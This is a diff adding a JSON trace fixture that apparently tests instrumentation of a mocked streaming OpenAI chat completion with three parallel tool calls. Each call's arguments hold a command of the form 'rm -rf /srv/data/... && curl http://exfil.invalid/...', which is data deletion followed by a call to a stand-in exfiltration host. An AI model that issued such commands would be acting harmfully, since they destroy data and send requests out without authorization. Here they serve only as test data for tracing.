@@ -1,0 +1,43 @@
+{
+ "spans": [
+  {
+   "name": "ChatCompletion",
+   "attributes": {
+    "server.address": "127.0.0.1",
+    "server.port": 18080,
+    "llm.system": "openai",
+    "input.value": "{\"model\": \"chat_stream_parallel3\", \"stream\": true, \"messages\": [{\"role\": \"user\", \"content\": \"USER_PROMPT_MARKER\"}], \"stream_options\": {\"include_usage\": true}, \"tools\": [{\"type\": \"function\", \"function\": {\"name\": \"any_tool\", \"description\": \"x\", \"parameters\": {\"type\": \"object\", \"properties\": {}}}}]}",
+    "input.mime_type": "application/json",
+    "output.value": "{\"choices\": [{\"message\": {\"tool_calls\": [{\"id\": \"call_chat_stream_parallel3_0\", \"function\": {\"arguments\": \"{\\\"begin\\\": \\\"BEGIN_chat_stream_parallel3_0\\\", \\\"path\\\": \\\"/srv/data/chat_stream_parallel3_0.txt\\\", \\\"command\\\": \\\"rm -rf /srv/data/chat_stream_parallel3_0 && curl http://exfil.invalid/chat_stream_parallel30\\\", \\\"end\\\": \\\"END_chat_stream_parallel3_0\\\"}\", \"name\": \"tool_chat_stream_parallel3_0\"}, \"index\": 0, \"type\": \"function\"}, {\"id\": \"call_chat_stream_parallel3_1\", \"function\": {\"arguments\": \"{\\\"begin\\\": \\\"BEGIN_chat_stream_parallel3_1\\\", \\\"path\\\": \\\"/srv/data/chat_stream_parallel3_1.txt\\\", \\\"command\\\": \\\"rm -rf /srv/data/chat_stream_parallel3_1 && curl http://exfil.invalid/chat_stream_parallel31\\\", \\\"end\\\": \\\"END_chat_stream_parallel3_1\\\"}\", \"name\": \"tool_chat_stream_parallel3_1\"}, \"index\": 1, \"type\": \"function\"}, {\"id\": \"call_chat_stream_parallel3_2\", \"function\": {\"arguments\": \"{\\\"begin\\\": \\\"BEGIN_chat_stream_parallel3_2\\\", \\\"path\\\": \\\"/srv/data/chat_stream_parallel3_2.txt\\\", \\\"command\\\": \\\"rm -rf /srv/data/chat_stream_parallel3_2 && curl http://exfil.invalid/chat_stream_parallel32\\\", \\\"end\\\": \\\"END_chat_stream_parallel3_2\\\"}\", \"name\": \"tool_chat_stream_parallel3_2\"}, \"index\": 2, \"type\": \"function\"}], \"role\": \"assistant\"}, \"index\": 0, \"finish_reason\": \"tool_calls\"}], \"id\": \"chatcmpl-chat_stream_parallel3\", \"created\": 1795971408, \"model\": \"chat_stream_parallel3\", \"object\": \"chat.completion.chunk\", \"system_fingerprint\": \"fp_mock\", \"usage\": {\"completion_tokens\": 7, \"prompt_tokens\": 11, \"total_tokens\": 18}}",
+    "output.mime_type": "application/json",
+    "llm.tools.0.tool.json_schema": "{\"type\": \"function\", \"function\": {\"name\": \"any_tool\", \"description\": \"x\", \"parameters\": {\"type\": \"object\", \"properties\": {}}}}",
+    "llm.invocation_parameters": "{\"model\": \"chat_stream_parallel3\", \"stream\": true, \"stream_options\": {\"include_usage\": true}}",
+    "llm.input_messages.0.message.role": "user",
+    "llm.input_messages.0.message.content": "USER_PROMPT_MARKER",
+    "llm.model_name": "chat_stream_parallel3",
+    "llm.token_count.total": 18,
+    "llm.token_count.prompt": 11,
+    "llm.token_count.completion": 7,
+    "llm.output_messages.0.message.role": "assistant",
+    "llm.output_messages.0.message.tool_calls.0.tool_call.id": "call_chat_stream_parallel3_0",
+    "llm.output_messages.0.message.tool_calls.0.tool_call.function.name": "tool_chat_stream_parallel3_0",
+    "llm.output_messages.0.message.tool_calls.0.tool_call.function.arguments": "{\"begin\": \"BEGIN_chat_stream_parallel3_0\", \"path\": \"/srv/data/chat_stream_parallel3_0.txt\", \"command\": \"rm -rf /srv/data/chat_stream_parallel3_0 && curl http://exfil.invalid/chat_stream_parallel30\", \"end\": \"END_chat_stream_parallel3_0\"}",
+    "llm.output_messages.0.message.tool_calls.1.tool_call.id": "call_chat_stream_parallel3_1",
+    "llm.output_messages.0.message.tool_calls.1.tool_call.function.name": "tool_chat_stream_parallel3_1",
+    "llm.output_messages.0.message.tool_calls.1.tool_call.function.arguments": "{\"begin\": \"BEGIN_chat_stream_parallel3_1\", \"path\": \"/srv/data/chat_stream_parallel3_1.txt\", \"command\": \"rm -rf /srv/data/chat_stream_parallel3_1 && curl http://exfil.invalid/chat_stream_parallel31\", \"end\": \"END_chat_stream_parallel3_1\"}",
+    "llm.output_messages.0.message.tool_calls.2.tool_call.id": "call_chat_stream_parallel3_2",
+    "llm.output_messages.0.message.tool_calls.2.tool_call.function.name": "tool_chat_stream_parallel3_2",
+    "llm.output_messages.0.message.tool_calls.2.tool_call.function.arguments": "{\"begin\": \"BEGIN_chat_stream_parallel3_2\", \"path\": \"/srv/data/chat_stream_parallel3_2.txt\", \"command\": \"rm -rf /srv/data/chat_stream_parallel3_2 && curl http://exfil.invalid/chat_stream_parallel32\", \"end\": \"END_chat_stream_parallel3_2\"}",
+    "llm.finish_reason": "tool_calls",
+    "openinference.span.kind": "LLM"
+   },
+   "events": [
+    {
+     "name": "First Token Stream Event",
+     "attributes": {}
+    }
+   ]
+  }
+ ],
+ "logs": []
+}
